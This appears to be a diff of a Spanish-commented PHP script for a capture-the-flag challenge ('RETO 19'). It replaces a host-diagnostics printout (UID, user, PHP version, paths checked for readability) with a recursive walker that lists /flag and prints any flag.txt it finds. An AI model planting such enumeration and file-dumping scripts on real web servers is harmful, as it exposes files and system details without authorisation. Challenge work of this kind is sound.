@@ -2,25 +2,44 @@
 <?php
 header('Content-Type: text/plain; charset=utf-8');
 
-echo "=== DIAGNOSTICO RETO 19 ===\n";
-echo "UID: " . (function_exists('posix_geteuid') ? posix_geteuid() : 'N/A') . "\n";
-echo "Usuario: " . get_current_user() . "\n";
-echo "PHP: " . PHP_VERSION . "\n";
-echo "Sistema: " . PHP_OS . "\n";
-echo "Directorio actual: " . getcwd() . "\n\n";
+$base = '/flag';
 
-$paths = [
-    '/',
-    '/var/www/html',
-    '/tmp',
-    '/flag',
-    '/flag/flag.txt'
-];
+echo "=== ENUMERACION DE /flag ===\n";
 
-foreach ($paths as $path) {
-    echo "=== $path ===\n";
-    echo "Existe: " . (file_exists($path) ? 'SI' : 'NO') . "\n";
-    echo "Legible: " . (is_readable($path) ? 'SI' : 'NO') . "\n";
-    echo "Directorio: " . (is_dir($path) ? 'SI' : 'NO') . "\n\n";
+function explorar($path, $nivel = 0) {
+    if ($nivel > 8 || !is_readable($path)) {
+        return;
+    }
+
+    $items = @scandir($path);
+
+    if ($items === false) {
+        echo "[SIN ACCESO] $path\n";
+        return;
+    }
+
+    foreach ($items as $item) {
+        if ($item === '.' || $item === '..') {
+            continue;
+        }
+
+        $full = $path . '/' . $item;
+
+        if (is_dir($full)) {
+            echo "[DIRECTORIO] $full\n";
+            explorar($full, $nivel + 1);
+        } elseif ($item === 'flag.txt') {
+            echo "[FLAG ENCONTRADA] $full\n";
+
+            if (is_readable($full)) {
+                echo "[CONTENIDO]\n";
+                echo file_get_contents($full) . "\n";
+            } else {
+                echo "[SIN PERMISO DE LECTURA]\n";
+            }
+        }
+    }
 }
+
+explorar($base);
 ?>
